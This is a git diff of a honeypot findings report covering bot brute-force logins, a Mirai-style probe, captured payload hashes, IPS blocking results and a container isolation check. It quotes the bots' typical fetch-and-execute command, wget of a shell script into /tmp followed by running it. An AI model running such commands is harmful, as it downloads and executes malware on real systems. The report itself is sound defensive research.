@@ -1,21 +1,26 @@
-# Findings: 18 hours on the open internet
+# Findings: 12.5 days on the open internet
 
-The honeypot ran on an AWS EC2 `t3.micro` in `ap-southeast-2` (Sydney) from **8 Dec 2026 ~19:40 UTC to 9 Dec 2026 ~14:00 UTC**, about 18 hours. Ports 22 (SSH) and 23 (Telnet) were open to the world; nothing advertised the host.
+The honeypot ran on an AWS EC2 `t3.micro` in `ap-southeast-2` (Sydney) from **8 Dec 2026 19:42 UTC to 21 Dec 2026 08:28 UTC**, about 12.5 days. Ports 22 (SSH) and 23 (Telnet) were open to the world; nothing advertised the host.
 
 Attacker IPs are shown with the last octet masked. Many of them are probably compromised home routers and cameras rather than the people behind the botnet. Payload URLs are defanged, and the file hashes are given in full so they can be looked up.
 
-## At a glance
+## At a glance (full run)
 
 | | |
 |---|---|
 | Time to first attack | **under 2 minutes** after the container started |
-| Sessions | **~435** |
-| Sessions that logged in with a default credential | **167 (38%)** |
-| Sessions that ran shell commands | **164 (38%)** |
-| Malware download scripts captured | **6 URLs, 6 unique SHA-256 hashes** |
-| IPs blocked by the IPS | **12** (6 brute force, 6 payload download), all confirmed in `iptables` |
+| Sessions | **7,407** from **1,141 unique IPs** (about 590 a day) |
+| Busiest day | **16 Dec 2026**, 699 sessions |
+| Failed login attempts | **2,581** |
+| Sessions that logged in with a default credential | **2,642 (36%)** |
+| Sessions that ran shell commands | **2,595 (35%)** |
+| Malware download URLs captured | **16**, with **15 unique SHA-256 hashes** |
+| IPs blocked by the IPS | **210** |
+| Network containment | **verified on the live host** (see [Isolation check](#isolation-check)) |
 
-## MITRE ATT&CK breakdown
+The full-run figures come from the pipeline's final report. The host's detailed end-of-run report and logs were lost when it was torn down, so **the breakdown below covers the first 18 hours** (8 Dec 19:42 to 9 Dec ~14:00 UTC, roughly 435 sessions), from the snapshot saved then. The shares in that window (38% default-credential logins) match the full run (36%) closely.
+
+## MITRE ATT&CK breakdown (first 18 hours)
 
 | Technique | Sessions | Share |
 |---|---|---|
@@ -33,7 +38,7 @@ The headline number is the first row: more than a third of all sessions got stra
 
 ## Case study: a Mirai-style HiSilicon probe
 
-One host, `211.232.241.x`, opened **150 Telnet sessions** in 18 hours, always logging in on the first attempt. Each session replayed the same script:
+One host, `211.232.241.x`, opened **150 Telnet sessions** in the first 18 hours, always logging in on the first attempt. Each session replayed the same script:
 
 ```text
 enable
@@ -58,7 +63,7 @@ What each step is for:
 
 The bot never downloaded a payload. The most likely reason is a gap in the disguise: Cowrie's default `/proc/cpuinfo` describes an **x86** CPU, while the honeypot claims to be `armv7l`, so the bot found no build it wanted. See [Limitations](#limitations-and-lessons).
 
-## Payload indicators
+## Payload indicators (first 18 hours)
 
 Download scripts fetched by bots that got further (typically `cd /tmp; wget http://.../x.sh; sh x.sh`):
 
@@ -83,6 +88,8 @@ bc59be1807fe2a891ac1cce6010d82d1034b235dfc30897799667b1825be9bd1
 
 ## Active IPS results
 
+Over the full run the IPS blocked **210 IPs**. The first 18 hours, in detail:
+
 | Reason | IPs blocked |
 |---|---|
 | `failed_logins>=5` | 6 |
@@ -105,14 +112,27 @@ bc59be1807fe2a891ac1cce6010d82d1034b235dfc30897799667b1825be9bd1
 
 Blocks landed steadily through the night, at most 5 minutes after the triggering session (the cron interval). `iptables -L HONEYPOT-IPS` held exactly 12 `DROP` rules, matching `data/blocked.json`.
 
+## Isolation check
+
+Before teardown, `scripts/check_isolation.sh` ran on the live host. It starts a throwaway container on the honeypot's Docker network and tries what a compromised honeypot would:
+
+```text
+Egress checks from network honeypot_honeynet:
+PASS  SSH out to the internet (tcp/22)               blocked
+PASS  AWS metadata service (169.254.169.254:80)      blocked
+PASS  HTTP out (tcp/80, allowed for payload capture) allowed
+
+[+] Containment OK
+```
+
 ## Limitations and lessons
 
 - **Recon-only bots slip through.** The busiest host (150 sessions) was never blocked: it always used a valid default password (0 failed logins) and never downloaded anything, so it met neither rule. A third rule, such as "N sessions per hour", would catch it.
 - **IoCs need a human check.** Bots also tried `1.1.1.1`, Cloudflare's DNS resolver, probably as a connectivity test or a placeholder. Fed blindly into a blocklist, that "indicator" would break DNS for whoever used it.
 - **The disguise has a hole.** The hostname, kernel string and SSH banner say "ARM medical gateway", but `cat /proc/cpuinfo` returns Cowrie's default x86 CPU. Mirai-style bots check exactly this before choosing a payload. Shipping an ARM `cpuinfo` in Cowrie's `honeyfs` would likely capture more binaries.
 - **No geolocation in this run.** MaxMind GeoLite2 databases weren't installed, so countries and ASNs show as `unknown`.
-- **Short window.** 18 hours is a snapshot; botnet activity varies by day and campaign.
+- **Detail lost at teardown.** The end-of-run report and raw logs weren't copied off before the instance was terminated, so the detailed tables cover only the first 18 hours. Copy `data/` and the Cowrie logs off the host *before* terminating it.
 
 ## Reproducing
 
-[DEPLOYMENT.md](DEPLOYMENT.md) has the full setup. The numbers above come from `data/report.md`, `scripts/ips_blocker.py --list` and `iptables -L HONEYPOT-IPS -n` on the live host.
+[DEPLOYMENT.md](DEPLOYMENT.md) has the full setup. The numbers above come from `data/report.md`, `scripts/ips_blocker.py --list`, `iptables -L HONEYPOT-IPS -n` and `scripts/check_isolation.sh` on the live host.
